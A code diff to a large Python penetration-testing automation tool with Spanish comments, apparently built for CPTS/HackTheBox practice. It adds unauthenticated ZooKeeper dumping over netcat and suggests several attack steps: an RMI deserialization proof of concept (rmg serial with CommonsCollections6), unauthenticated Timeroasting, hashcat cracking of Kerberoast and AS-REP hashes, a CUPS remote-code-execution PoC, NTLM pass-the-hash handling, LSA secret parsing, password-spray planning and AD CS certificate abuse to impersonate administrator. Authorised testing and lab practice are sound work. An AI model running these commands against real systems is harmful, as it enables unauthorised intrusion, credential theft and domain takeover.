+                        "-severity low,medium,high,critical   # fuzz DAST de parámetros (SSTI/SSRF/SQLi/XSS/CRLF/LFI) sobre las URLs que vio katana")
                 # A#13 IDOR candidates: params con pinta de ref + valor seq/hash + JS crawleado.
                 _js_bodies = []
                 for _u in crawled["urls"][:40]:
@@ -11624,6 +11919,49 @@ def fp_memcached(ip, ports, services, host, deep):
     return res
 
 
+def fp_zookeeper(ip, ports, services, host, deep):
+    """Apache ZooKeeper (2181/tcp): coordinación distribuida. Por defecto NO autentica y responde
+    a los comandos de 4 letras ('four-letter words'): 'envi' filtra el entorno (user.home, java.*,
+    a veces credenciales), 'conf' la config, 'dump' las sesiones, 'srvr'/'stat' la versión. Lectura
+    directa por socket, igual que fp_memcached. Muchos despliegues modernos devuelven 'is not
+    executed because it is not in the whitelist' si 4lw.commands.whitelist está restringido — eso ya
+    es un hallazgo (está, pero endurecido)."""
+    res = _fp("zookeeper", "Apache ZooKeeper", [p["port"] for p in ports])
+    for p in ports:
+        port = p["port"]
+        got_any = False
+        for flw, note in (("envi", "entorno (user.home, java.*; a veces secretos)"),
+                          ("srvr", "versión y modo del servidor"),
+                          ("conf", "configuración del servicio"),
+                          ("dump", "sesiones y nodos efímeros")):
+            try:
+                with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
+                    s.settimeout(6)
+                    s.connect((ip, port))
+                    s.sendall(flw.encode() + b"\n")
+                    data = s.recv(8192).decode("latin-1", "replace")
+            except OSError as e:
+                data = f"error: {e}"
+            # 'not in the whitelist' = el comando existe pero está vetado (ZK endurecido): no es un OK
+            # de volcado, pero confirma que hay un ZooKeeper vivo escuchando.
+            whitelisted_off = "whitelist" in data.lower()
+            ok = bool(data) and "error:" not in data[:6] and not whitelisted_off
+            got_any = got_any or ok
+            _step(res, f"{flw} @ {ip}:{port} (socket, four-letter word)", ok, data[:2000], note=note)
+        if got_any:
+            res["findings"].append(("alta", f"ZooKeeper {port}: accesible SIN autenticación — los comandos "
+                                    "de 4 letras ('envi'/'conf'/'dump') filtran entorno, config y sesiones"))
+        res["next"] += [
+            f"echo envi | nc {ip} {port}   # entorno (user.home, rutas, a veces credenciales)",
+            f"echo conf | nc {ip} {port}   # configuración (dataDir, puertos, clientPort)",
+            f"echo dump | nc {ip} {port}   # sesiones y znodes efímeros",
+            f"zkCli.sh -server {ip}:{port}   # cliente interactivo: 'ls /' y 'get /<znode>' para leer datos (a veces secretos de apps)",
+        ]
+    for lbl, txt in _nse_for(services, host, ("zookeeper",)):
+        _step(res, f"nmap {lbl}", True, txt, note="lo que ya sacó nmap para ZooKeeper")
+    return res
+
+
 def fp_ajp(ip, ports, services, host, deep):
     """AJP (8009): conector de Tomcat. Objetivo típico = Ghostcat (CVE-2020-1938):
     leer/incluir ficheros del webroot (web.xml, y RCE si se puede subir un JSP)."""
@@ -11642,7 +11980,9 @@ def fp_rmi(ip, ports, services, host, deep):
     port = ports[0]["port"]
     res = fp_generic("rmi", "Java RMI", ip, ports, services, host, ("rmi",), [
         f"nmap -p{port} --script rmi-dumpregistry,rmi-vuln-classloader {ip}",
-        f"java -jar BaRMIe.jar -enum {ip} {port}   # enumerar objetos RMI expuestos",
+        f"rmg enum {ip} {port}   # remote-method-guesser: enumera objetos/bound-names, detecta deserialización, codebase, JMX y activation (sustituto moderno de BaRMIe, que está sin mantener)",
+        f"rmg serial {ip} {port} CommonsCollections6 'id' --bound-name <nombre>   # PoC de deserialización contra un bound-name vulnerable (paso MANUAL; ajusta el gadget)",
+        f"java -jar BaRMIe.jar -enum {ip} {port}   # alternativa clásica (BaRMIe) si no tienes rmg",
         "# Deserialización: ysoserial + el gadget adecuado si hay endpoint vulnerable",
     ])
     res["findings"].append(("media", f"Java RMI expuesto ({port}) — objetos remotos / deserialización Java"))
@@ -11820,7 +12160,9 @@ def _kerbrute_run_pass(res, kb, ip, domain, wl, base):
                 warn(f"no pude guardar el fichero de hashes: {_swallowed}")
         res["findings"].append(("alta", f"Kerberos: {len(hashes)} hash(es) AS-REP ya volcados por kerbrute"
                                 + (f" (→ {base / _hf})" if base else "") + " — crackear OFFLINE, sin tocar el dominio"))
-        res["next"].append(f"hashcat -m 18200 {_hf} /usr/share/wordlists/rockyou.txt   # crackea los AS-REP que kerbrute ya volcó (o john --format=krb5asrep)")
+        _kb_modes = _hashcat_roast_modes("\n".join(hashes))   # etype real del dump (kerbrute suele dar RC4, pero no se asume)
+        _kb_m = "/".join(_kb_modes) if _kb_modes else "18200"
+        res["next"].append(f"hashcat -m {_kb_m} {_hf} /usr/share/wordlists/rockyou.txt   # crackea los AS-REP que kerbrute ya volcó (o john --format=krb5asrep)")
     # #18: cobertura real del enum (cuántos nombres probó) desde la línea 'Done!' de kerbrute, para
     # que el operador sepa si la lista fue amplia o mínima.
     cov = _parse_kerbrute_coverage(out)
@@ -12112,7 +12454,12 @@ def fp_kerberos(ip, ports, services, host, deep, domain=None, base=None, has_cre
         # verdad, solo usa el login como disparador). El rango de RIDs por defecto es 1-2^31 — acótalo
         # (-o rids=500-2000) o puede tardar/ser muy ruidoso. Hash en formato hashcat ($sntp-ms$...) —
         # revisa el modo exacto con 'hashcat --help | grep -i sntp' (no inventado aquí).
-        f"nxc smb {ip} -u '' -p '' -M timeroast   # hashes de cuentas de equipo/trust por NTP sin autenticar (nxc/modules/timeroast.py NO parsea rangos: '-o rids=500-2000' revienta el módulo con TypeError; el módulo ya se autolimita con su temporizador de give-up)",
+        # Vía PRIMARIA en un DC endurecido: el timeroast.py standalone (SecuraBV/Timeroast) habla
+        # MS-SNTP directo por UDP/123 SIN autenticar y SIN sesión SMB — el único camino cuando el DC
+        # rechaza el bind null y el guest está deshabilitado (justo donde el '-M timeroast' de nxc NO
+        # dispara, ver arriba). La línea de nxc queda como secundaria (vale si SÍ aceptan null/guest).
+        f"python3 timeroast.py {ip} -o timeroast.hashes   # Timeroasting SIN autenticar (SecuraBV/Timeroast, MS-SNTP UDP/123): saca hashes de cuentas de equipo/trust aunque el DC rechace sesión null/guest SMB. Crackea: hashcat -m 31300 --username timeroast.hashes rockyou.txt (hashcat>=7.0; --username descarta el RID), o timecrack.py del repo",
+        f"nxc smb {ip} -u '' -p '' -M timeroast   # (secundaria) igual pero vía nxc: SOLO dispara si el DC acepta un login SMB null/guest (nxc/modules/timeroast.py NO parsea rangos: '-o rids=500-2000' revienta el módulo con TypeError; se autolimita con su temporizador de give-up)",
     ]
     for lbl, txt in _nse_for(services, host, ("krb5", "kerberos")):
         _step(res, f"nmap {lbl}", True, txt, note="lo que ya sacó nmap para Kerberos")
@@ -12352,6 +12699,11 @@ def fp_ipp(ip, ports, services, host, deep):
     res["next"] += [
         f"curl -s http://{ip}:{port}/printers/   # impresoras configuradas (si no pide auth)",
         f"nmap -p{port} --script cups-info,cups-queue-info {ip}   # versión y colas de CUPS",
+        # La cadena RCE de 2024 NO es cupsd en TCP/631: es cups-browsed, que escucha en UDP/631. Un
+        # datagrama con una IPP URL de callback hace que el objetivo conecte de vuelta a tu servidor
+        # IPP malicioso → impresora envenenada → RCE al imprimir (CVE-2024-47076/47175/47176/47177).
+        f"sudo nmap -sU -p631 {ip}   # ¿cups-browsed escuchando en UDP/631? (vector real de CVE-2024-47176)",
+        f"# PoC: evilcups (RomanrB2) — levanta un IPP server y manda el datagrama a udp/631 de {ip}; con un trabajo de impresión = RCE (paso MANUAL/activo)",
     ]
     return res
 
@@ -12446,12 +12798,23 @@ def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=Non
           "por cada servicio se lanza la enumeración manual del path CPTS: credenciales por defecto y lecturas sin autenticar (solo lectura)")
     out = []
     if domains or extra_domain:
-        out.append(fp_whois(domains, extra_domain))
-        out.append(fp_ctlogs(domains, extra_domain))
-        out.append(fp_subdomains(domains, extra_domain))
+        # Los 4 lookups PASIVOS (whois/crt.sh/subdominios/wayback) pegan a 4 servicios externos
+        # DISTINTOS (servidor whois, crt.sh, api.hackertarget.com, archive.org) y NINGUNO toca la IP
+        # objetivo → se lanzan en paralelo: añaden cero carga al objetivo y no imprimen por consola
+        # (solo _step/res), así que no se pisan en stdout. _tls_inherit mantiene su commands.log y
+        # etiqueta. fp_subdomains_active (DNS ACTIVO, ya paralelo por dentro) y fp_dns_nameservers se
+        # dejan en serie para no anidar pools. El orden de `out` se conserva idéntico al de antes.
+        with concurrent.futures.ThreadPoolExecutor(max_workers=4) as _osex:
+            _f_whois = _osex.submit(_tls_inherit(fp_whois), domains, extra_domain)
+            _f_ctlogs = _osex.submit(_tls_inherit(fp_ctlogs), domains, extra_domain)
+            _f_subs = _osex.submit(_tls_inherit(fp_subdomains), domains, extra_domain)
+            _f_wb = _osex.submit(_tls_inherit(fp_wayback), domains, extra_domain)
+        out.append(_f_whois.result())
+        out.append(_f_ctlogs.result())
+        out.append(_f_subs.result())
         out.append(fp_subdomains_active(ip, domains, extra_domain, vhost_wordlist or DNS_WORDLIST,
                                         no_vhost_fuzz=no_vhost_fuzz))
-        out.append(fp_wayback(domains, extra_domain))
+        out.append(_f_wb.result())
         out.append(fp_dns_nameservers(domains, extra_domain, dc_ip=ip))
     # kerberos se procesa EL ÚLTIMO a propósito (no por número de puerto, que lo pondría
     # antes que smb/ldap): kerbrute userenum es SIEMPRE el último recurso (ver fp_kerberos),
@@ -12569,6 +12932,8 @@ def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=Non
                 out.append(fp_couchdb(ip, ports, services, host, deep))
             elif proto == "memcached":
                 out.append(fp_memcached(ip, ports, services, host, deep))
+            elif proto == "zookeeper":
+                out.append(fp_zookeeper(ip, ports, services, host, deep))
             elif proto == "ajp":
                 out.append(fp_ajp(ip, ports, services, host, deep))
             elif proto == "rmi":
@@ -13567,10 +13932,11 @@ def _db_enum_mssql(res, ip, port, user, password, is_hash):
         tgt = f"{user}@{ip}" if is_hash else f"{user}:{password}@{ip}"   # impacket parte por el ÚLTIMO @
         cmd = ["impacket-mssqlclient", tgt, "-port", str(port)]
         if is_hash:
-            cmd += ["-hashes", password]
+            cmd += ["-hashes", _impacket_hashes(password)]   # NT suelto → 'LM:NT' (impacket parte por ':')
         if wauth:
             cmd.append("-windows-auth")
-        _, out = run_capture(cmd, timeout=35, input_text=f"{query}\nexit\n", quiet=True)
+        _, out = run_capture(cmd, timeout=35, input_text=f"{query}\nexit\n", quiet=True,
+                             mask=((password,) if (password and not SHOW_SECRETS) else ()))
         return out or ""
     # Windows-auth para cuentas de dominio/locales (lo normal en la pila Windows); SQL-auth (sin
     # flag) para logins SQL tipo 'sa'. Se prueba el modo más probable; si da fallo de login CLARO
@@ -14159,18 +14525,20 @@ def _probe_lockout_policy(ip):
     — esto NO es un intento de fuerza bruta más). Puro informativo y best-effort: si nxc no
     está, el puerto está cerrado, o ninguna identidad consigue sesión, no hay nada que hacer
     salvo avisar que no se pudo comprobar — nunca bloquea el spray por su cuenta, solo
-    informa la decisión. Devuelve (checked, locked_out, detail)."""
+    informa la decisión. Devuelve (checked, locked_out, detail, raw_out) — `raw_out` es la salida
+    cruda de --pass-pol para que el llamante NO tenga que volver a lanzar el MISMO comando (el
+    planner de spray la reaprovecha con _parse_pass_pol en vez de un 2º round-trip a nxc)."""
     nxc = nxc_bin()
     if not nxc:
-        return False, None, "nxc/netexec no está instalado"
+        return False, None, "nxc/netexec no está instalado", ""
     for user, lbl in NXC_ANON_IDS:
         rc, out = run_capture([nxc, "smb", ip, "-u", user, "-p", "", "--pass-pol"], timeout=15)
         if "Account Lockout Threshold" in out:
             m = re.search(r"Account Lockout Threshold:\s*(\S+)", out, re.I)
             val = m.group(1) if m else "?"
             no_lockout = bool(re.search(r"Account Lockout Threshold:\s*(None|0)\b", out, re.I))
-            return True, not no_lockout, f"Account Lockout Threshold: {val} (vía {lbl})"
-    return False, None, "sin sesión SMB (null/guest/Administrator) para leer la política"
+            return True, not no_lockout, f"Account Lockout Threshold: {val} (vía {lbl})", out
+    return False, None, "sin sesión SMB (null/guest/Administrator) para leer la política", ""
 
 
 def _numeric_args_error(args):
@@ -14217,7 +14585,7 @@ def confirm_creds_spray(args, targets=None):
         ip = targets[0][0]
         info(f"--user-list/--pass-list grande: compruebo antes si hay política de bloqueo de "
              f"cuentas en {ip} (SMB --pass-pol, null/guest/Administrator)…")
-        checked, locked, detail = _probe_lockout_policy(ip)
+        checked, locked, detail, pol_raw = _probe_lockout_policy(ip)
         if checked and locked:
             pol_note = (f" ⚠ POLÍTICA DE BLOQUEO ACTIVA ({detail}) — con {n} intentos por "
                         "servicio el riesgo de bloquear cuentas es REAL, no teórico.")
@@ -14226,9 +14594,9 @@ def confirm_creds_spray(args, targets=None):
             # resto del flow si algo falla.
             nxc = nxc_bin()
             if nxc:
-                _rc, _pol_out = run_capture([nxc, "smb", ip, "-u", "", "-p", "",
-                                             "--pass-pol"], timeout=15)
-                policy = _parse_pass_pol(_pol_out) if _pol_out else {}
+                # Reusa la salida de --pass-pol que _probe_lockout_policy YA capturó (pol_raw) en vez
+                # de relanzar el MISMO `nxc smb --pass-pol` — era un round-trip idéntico y redundante.
+                policy = _parse_pass_pol(pol_raw) if pol_raw else {}
                 _rcu, _us_out = run_capture([nxc, "smb", ip, "-u", "", "-p", "",
                                              "--users"], timeout=20)
                 badpwd = _parse_badpwd_from_users(_us_out or "")
@@ -14301,7 +14669,9 @@ def parse_provided_creds(args, windows=False):
                 # _unquote_cred: una línea 'admin:'T0mc@tAdm1n'' (valor pegado de un .yml/writeup
                 # entre comillas) pierde las comillas envolventes; si no, nxc recibiría la contraseña
                 # CON las comillas y el login fallaría (operador, creds de HTB Authority).
-                creds.append((_unquote_cred(u.strip()), _unquote_cred(p)))
+                _cp = _unquote_cred(p)
+                _register_secret(_cp)   # --creds-file es una lista acotada de pares explícitos → seguro registrarla
+                creds.append((_unquote_cred(u.strip()), _cp))
         except OSError as e:
             warn(f"no pude leer --creds-file {args.creds_file}: {e}")
     seen, out = set(), []
@@ -14448,13 +14818,19 @@ def _parse_nxc_lsa(out):
         if mm:
             machine.append(payload.replace("\x00", ""))
             continue
-        cm = re.match(r"^([^\s:]+):(.+)$", payload)
-        if cm:
-            user, secret = cm.group(1), cm.group(2)
+        # Secreto en texto claro: partimos por el PRIMER ':' en vez de exigir una etiqueta sin
+        # espacios. secretsdump (lo que nxc --lsa envuelve) emite cuentas con espacio en el
+        # nombre que el viejo regex '^([^\s:]+):' descartaba y acababan en `raw` (ni hallazgo
+        # 'texto claro' ni al pool de reutilización): '(Unknown User):<pw>' (DefaultPassword/
+        # autologon y servicios _SC_ sin resolver), 'NT AUTHORITY\LocalService:<pw>', etc. Y la
+        # contraseña de ASPNET se formatea 'ASPNET: <pw>' (espacio tras ':') → .strip() quita ese
+        # espacio inicial para no reutilizar una contraseña malformada.
+        if ":" in payload:
+            user, secret = payload.split(":", 1)
             if _hashish.match(secret):
                 machine.append(payload.replace("\x00", ""))   # hash de un usuario (raro en LSA) → trátalo como secreto, no password
             else:
-                creds.append((user.replace("\x00", ""), secret))
+                creds.append((user.replace("\x00", ""), secret.strip()))
             continue
         raw.append(payload)
     return {"dpapi": dpapi, "nlkm": nlkm, "mscache": mscache, "machine": machine,
@@ -15784,10 +16160,21 @@ def _nxc_display_items(out, header):
 
 
 def _parse_enum_impersonate(out):
-    """nxc/modules/enum_impersonate.py (v1.5.1): log.success('Users with impersonation rights:') y
-    por login log.display(f'  - {user}') → '[*]   - user'. Sin ninguno: log.fail('No users with
-    impersonation rights found.'). Devuelve la lista de logins."""
-    return _nxc_display_items(out, "Users with impersonation rights")
+    """nxc/modules/enum_impersonate.py: log.success('Users with impersonation rights:') y por
+    concesión un log.display. El formato DERIVÓ con las versiones de nxc: v1.5.1 emitía '  - {user}'
+    (solo el grantee); el nxc actual (git/pipx) emite '  - {grantee} can impersonate: {target}'. El
+    parser viejo devolvía todo lo que iba tras '  - ', con lo que en nxc moderno soltaba cadenas como
+    'sa can impersonate: dbo' y el hallazgo salía corrupto ('puede IMPERSONAR a sa can impersonate:
+    dbo'). Devuelve lista de pares (grantee, target) — target='' en el formato viejo. Sin ninguno:
+    log.fail('No users with impersonation rights found.'). Puro."""
+    pairs = []
+    for it in _nxc_display_items(out, "Users with impersonation rights"):
+        if " can impersonate: " in it:
+            g, t = it.split(" can impersonate: ", 1)
+            pairs.append((g.strip(), t.strip()))
+        else:
+            pairs.append((it.strip(), ""))
+    return pairs
 
 
 def _parse_enum_links(out):
@@ -16418,6 +16805,44 @@ def _count_roast(out):
     return len(re.findall(r"\$krb5(?:asrep|tgs)\$", out or ""))
 
 
+_KRB_ETYPE_RE = re.compile(r"\$krb5(asrep|tgs)\$(\d+)\$")
+# etype del hash volcado → modo hashcat REAL. GetUserSPNs/GetNPUsers con -request devuelven el etype
+# que dé el KDC: una cuenta AES-only (msDS-SupportedEncryptionTypes sin RC4, cada vez más común en AD
+# moderno/endurecido y en HTB/CPTS recientes) devuelve $krb5tgs$18$/$17$ (AES256/128), que NO crackea
+# con -m 13100 (RC4). Mapa confirmado en la doc de hashcat.
+_HASHCAT_ROAST_MODES = {
+    ("tgs", "23"): "13100", ("tgs", "17"): "19600", ("tgs", "18"): "19700",
+    ("asrep", "23"): "18200", ("asrep", "17"): "32100", ("asrep", "18"): "32100",
+}
+
+
+def _hashcat_roast_modes(text):
+    """Lista ORDENADA (sin repetir) de los modos hashcat que tocan según el/los etype presentes en
+    los hashes de roast volcados ($krb5tgs$/$krb5asrep$). P.ej. ['13100'] (RC4), ['19700'] (AES256),
+    o ['13100','19700'] si el dump mezcla cuentas RC4 y AES. [] si no hay hash reconocible. Puro."""
+    modes = []
+    for kind, et in _KRB_ETYPE_RE.findall(text or ""):
+        m = _HASHCAT_ROAST_MODES.get((kind, et))
+        if m and m not in modes:
+            modes.append(m)
+    return modes
+
+
+def _hashcat_roast_modes_file(path):
+    """Como _hashcat_roast_modes pero leyendo el fichero -outputfile (kerb.txt/asrep.txt). [] si no se
+    puede leer."""
+    try:
+        return _hashcat_roast_modes(Path(path).read_text(encoding="utf-8", errors="replace"))
+    except OSError:
+        return []
+
+
+def _roast_hashcat_hint(modes):
+    """Fragmento ' (hashcat -m X)' con los modos detectados, o '' si no se leyó ninguno (el texto ya
+    dice 'crackear con hashcat' a secas, no hay que mentir con un modo). Con varios: '-m 13100/19700'."""
+    return f" (hashcat -m {'/'.join(modes)})" if modes else ""
+
+
 def _file_sig(path):
     """(mtime_ns, tamaño) de `path`, o None si no existe. Para saber si un comando REESCRIBIÓ su
     fichero de salida: un kerb.txt/asrep.txt de una ejecución anterior (o de otra credencial) no
@@ -16841,7 +17266,7 @@ def _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain, base_dn, auth_a
                     f"{_tk_gus} {_tk_auth} -request-user {shlex.quote(acc)} -dc-ip {ip} -outputfile tgs_{acc}.hash   "
                     f"# 2) pides SOLO el TGS de '{acc}' (no de todo el dominio) → hash crackeable")
                 res["next"].append(
-                    f"hashcat -m 13100 tgs_{acc}.hash /usr/share/wordlists/rockyou.txt   # 3) crackea offline (TGS = modo 13100)")
+                    f"hashcat -m 13100 tgs_{acc}.hash /usr/share/wordlists/rockyou.txt   # 3) crackea offline (TGS RC4 = 13100; si el hash es $krb5tgs$18$/$17$ = AES, usa -m 19700/19600)")
                 res["next"].append(
                     f"{_tk_base} set object {shlex.quote(acc)} servicePrincipalName   "
                     f"# 4) LIMPIEZA: borra el SPN que plantaste (sin -v lo quita) — deja la cuenta como estaba")
@@ -17049,6 +17474,17 @@ def _parse_gmsa_unreadable(out):
 
 
 _LM_HASH_EMPTY = "aad3b435b51404eeaad3b435b51404ee"   # LM de la contraseña vacía (sin LM real)
+
+
+def _impacket_hashes(secret):
+    """Normaliza un hash NT al formato 'LM:NT' que impacket espera en '-hashes' (hace
+    options.hashes.split(':')). Si `secret` YA trae ':' (el usuario pasó 'LM:NT', o un dump
+    SAM 'lm:nt') se devuelve tal cual: anteponer otro LM daría 3 trozos y reventaría el split
+    con ValueError → rc!=0 → 0 hashes, reportado en silencio como 'sin SPNs/sin AS-REP/sin
+    DCSync/sin bases' (el falso negativo mudo clásico). Si NO trae ':' (hash NT suelto, lo
+    normal de los dumps SAM/LSASS que alimentan el pool de reutilización) se antepone el LM
+    vacío. Puro → testeable sin red."""
+    return secret if (secret and ":" in secret) else f"{_LM_HASH_EMPTY}:{secret}"
 
 
 def _secretsdump_hash(out, user):
@@ -17758,9 +18194,18 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                 _cdname = cd["name"]
                 _tgt = cd["targets"][0] if cd["targets"] else "cifs/OBJETIVO"
                 _pt = cd["protocol_transition"]
+                # Solo cuando ADEMÁS de transición de protocolo el SPN apunta a un servicio del DC es un
+                # camino REAL a Domain Admin (lo coge la arista 'constrained_pt' del grafo por la coletilla
+                # 'hacia un servicio del DC'). Contra un miembro NO escala: queda como hallazgo, sin arista.
+                _pt_dc = _pt and _spn_targets_dc(cd["targets"], dc_host)
+                _pt_phrase = ""
+                if _pt:
+                    _pt_phrase = (" CON transición de protocolo (S4U2Self, no necesita que la víctima se "
+                                  "autentique)")
+                    if _pt_dc:
+                        _pt_phrase += " hacia un servicio del DC"
                 _cd_f = (f"AD (cred {u}): delegación RESTRINGIDA en {_cdname}"
-                         + (" CON transición de protocolo (S4U2Self, no necesita que la víctima se "
-                            "autentique)" if _pt else "")
+                         + _pt_phrase
                          + " → puede suplantar a cualquier usuario (incl. un Domain Admin) contra: "
                          + ", ".join(cd["targets"][:6] or ["(sin SPN legible)"]))
                 if _add_once(res, "critica" if _pt else "alta", _cd_f, f"constrained-deleg {_cdname}", seen):
@@ -18141,7 +18586,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         # GetUserSPNs no llega ni a autenticar y n=0 se reporta como "sin SPNs" en silencio.
         # dc_host (FQDN del DC, ya resuelto por el llamante — ver _creds_enum/certipy arriba)
         # evita esa resolución. Mismo patrón que certipy ('-target dc_host', más abajo).
-        k_auth = ((["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else [])
+        k_auth = ((["-hashes", _impacket_hashes(secret)] if is_hash else [])
                   + (["-k", "-dc-host", dc_host] if (use_krb and dc_host) else (["-k"] if use_krb else [])))
         k_ident = f"{domain}/{u}:{'' if is_hash else (secret or '')}"
         _k_cmd = [getuserspns, k_ident] + k_auth + ["-request", "-dc-ip", ip, "-outputfile", kerb_outfile]
@@ -18170,7 +18615,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                    + (" — CORTADO por timeout" if (rc is None and _getuserspns_have) else "")
                    + ("" if _getuserspns_have else " — impacket (GetUserSPNs) no está instalado"))
         if n:
-            res["findings"].append(("alta", f"LDAP (cred {u}): {n} hash(es) de Kerberoast (cuentas con SPN) → {kerb_outfile} (crackear con hashcat){_kpart}"))
+            _k_modes = _roast_hashcat_hint(_hashcat_roast_modes_file(kerb_outfile))   # modo REAL según etype (RC4 vs AES)
+            res["findings"].append(("alta", f"LDAP (cred {u}): {n} hash(es) de Kerberoast (cuentas con SPN) → {kerb_outfile} (crackear con hashcat{_k_modes}){_kpart}"))
         elif _KRB_SKEW_RE.search(out or ""):
             res["findings"].append(("media",
                 f"LDAP (cred {u}): Kerberoast (GetUserSPNs) NO CONCLUYENTE — reloj local desincronizado "
@@ -18199,7 +18645,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     if domain:
         # Mismo arreglo (y mismo falso negativo real, visto en vivo) que GetUserSPNs arriba:
         # '-k' sin '-dc-host' falla contra un DC con NTLM desactivado (ver comentario arriba).
-        g_auth = ((["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else [])
+        g_auth = ((["-hashes", _impacket_hashes(secret)] if is_hash else [])
                   + (["-k", "-dc-host", dc_host] if (use_krb and dc_host) else (["-k"] if use_krb else [])))
         g_ident = f"{domain}/{u}:{'' if is_hash else (secret or '')}"
         _g_cmd = [getnpusers, g_ident] + g_auth + ["-request", "-dc-ip", ip, "-outputfile", asrep_outfile]
@@ -18222,7 +18668,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                    + (" — CORTADO por timeout" if (rc is None and _getnpusers_have) else "")
                    + ("" if _getnpusers_have else " — impacket (GetNPUsers) no está instalado"))
         if n:
-            res["findings"].append(("alta", f"LDAP (cred {u}): {n} hash(es) de AS-REP (cuentas sin preauth) → {asrep_outfile} (crackear con hashcat){_gpart}"))
+            _g_modes = _roast_hashcat_hint(_hashcat_roast_modes_file(asrep_outfile))   # modo REAL según etype (RC4 vs AES)
+            res["findings"].append(("alta", f"LDAP (cred {u}): {n} hash(es) de AS-REP (cuentas sin preauth) → {asrep_outfile} (crackear con hashcat{_g_modes}){_gpart}"))
         elif _KRB_SKEW_RE.search(out or ""):
             res["findings"].append(("media",
                 f"LDAP (cred {u}): AS-REP roast (GetNPUsers) NO CONCLUYENTE — reloj local desincronizado "
@@ -18392,6 +18839,12 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         # camino real: relay NTLM contra /certsrv (mismo texto que el hallazgo gemelo de
         # enum_ca anónimo, unas fases antes, para que no se duplique si ambos lo detectan).
         _tmpl_escs = [e for e in escs if e != "ESC8"]
+        # Host de la CA (DNS Name de 'certipy find', no siempre el DC) ya entrecomillado, para los
+        # 'certipy req -k' que usan el ticket de la VÍCTIMA (ESC9/ESC16): esas líneas son SIEMPRE
+        # Kerberos y SIN '-target <FQDN>' certipy arma el SPN desde la IP → KDC_ERR_S_PRINCIPAL_UNKNOWN.
+        # El fixup _creds_enum_fix_certipy_conn solo inyecta -target cuando el OPERADOR autenticó por
+        # Kerberos (use_krb), que en el caso normal (password) es None → aquí se pone a mano.
+        _ca_tgt_q = shlex.quote(_pcf["ca_dns"][0] if _pcf["ca_dns"] else (dc_host or "CA_FQDN"))
         if "ESC8" in escs:
             _esc8_f = ("SMB: AD CS presente y Web Enrollment por HTTP (ESC8) habilitado — relay NTLM contra "
                        "la URL /certsrv emite certificados a nombre de la cuenta coerced. Vía estándar: "
@@ -18399,22 +18852,41 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             if not any(t == _esc8_f for _s, t in res["findings"]):
                 res["findings"].append(("critica", _esc8_f))
         if _tmpl_escs:
-            _adcs_crit = (
-                f"AD CS: plantilla(s) vulnerable(s) {', '.join(_tmpl_escs)} — revisa la salida cruda de 'certipy "
-                "find'; 'certipy req' pide el certificado de la plantilla afectada (paso MANUAL, no se encadena solo)")
-            res["findings"].append(("critica", _adcs_crit))
-            # G1+G2: el paso CONCRETO que explota ESTE hallazgo (certipy req con los nombres
-            # reales → certipy auth con el .pfx emitido), vinculado con _attach_cmd para que
-            # quick_wins muestre ESTA cadena y no los primeros-N genéricos del pool LDAP.
-            # El par req/auth lo arma _certipy_req_auth_cmds: para ESC1/ESC6 mete el '-upn
-            # administrator' (sin él NO hay escalada) y el .pfx sale como administrator.pfx;
-            # para el resto pide el cert tal cual. certipy nombra el .pfx según el UPN pedido.
-            _req_cmd, _auth_cmd, _pkinit_fb = _certipy_req_auth_cmds(u, domain, certipy_shown_sec, _ca0, _tplq(_tmpl_escs[0]), _tmpl_escs, ip, _sub_note)
-            _attach_cmd(res, _adcs_crit, [_req_cmd, _auth_cmd])
-            # N8: el UnPAC de 'certipy auth' a veces falla (reloj/KDC parcheado) → damos la
-            # cadena MANUAL de PKINITtools (gettgtpkinit→getnthash) como fallback en los pasos
-            # (no en quick_wins: el camino primario sigue siendo el par req/auth de arriba).
-            res["next"].append(_pkinit_fb)
+            # Solo para ESC1/ESC6/ESC13 el 'certipy req' PLANO es la escalada: ESC1/ESC6 llevan
+            # '-upn administrator' automático (sin él solo pides TU propio cert, no hay subida) y
+            # ESC13 concede al autenticar el grupo ligado por la issuance policy. Para los ESC de
+            # nivel-CA (ESC7 ManageCA, ESC11 ICPR-relay, ESC16 SID-off) o multi-paso (ESC2/ESC3
+            # agente, ESC4 reescritura, ESC9 UPN-swap, ESC15 app-policies) un 'certipy req -template
+            # X' plano NO escala — y muchos ni tienen plantilla vulnerable, con lo que _tplq daría
+            # el placeholder 'TEMPLATE' y el titular MENTIRÍA ('plantilla vulnerable ESC7' cuando
+            # ESC7 es una ACL de la CA). Esos los cubren las ramas dedicadas de más abajo; aquí NO
+            # se adjunta un req plano que engañe. (#bug quick-win ESC genérico mal disparado.)
+            _plain_req_escs = [e for e in _tmpl_escs if e in ("ESC1", "ESC6", "ESC13")]
+            if _plain_req_escs:
+                _adcs_crit = (
+                    f"AD CS: plantilla(s) vulnerable(s) {', '.join(_tmpl_escs)} — revisa la salida cruda de 'certipy "
+                    "find'; 'certipy req' pide el certificado de la plantilla afectada (paso MANUAL, no se encadena solo)")
+                res["findings"].append(("critica", _adcs_crit))
+                # G1+G2: el paso CONCRETO que explota ESTE hallazgo (certipy req con los nombres
+                # reales → certipy auth con el .pfx emitido), vinculado con _attach_cmd para que
+                # quick_wins muestre ESTA cadena y no los primeros-N genéricos del pool LDAP.
+                # El par req/auth lo arma _certipy_req_auth_cmds: para ESC1/ESC6 mete el '-upn
+                # administrator' (sin él NO hay escalada) y el .pfx sale como administrator.pfx;
+                # para ESC13 pide el cert tal cual. certipy nombra el .pfx según el UPN pedido.
+                _req_cmd, _auth_cmd, _pkinit_fb = _certipy_req_auth_cmds(u, domain, certipy_shown_sec, _ca0, _tplq(_plain_req_escs[0]), _plain_req_escs, ip, _sub_note)
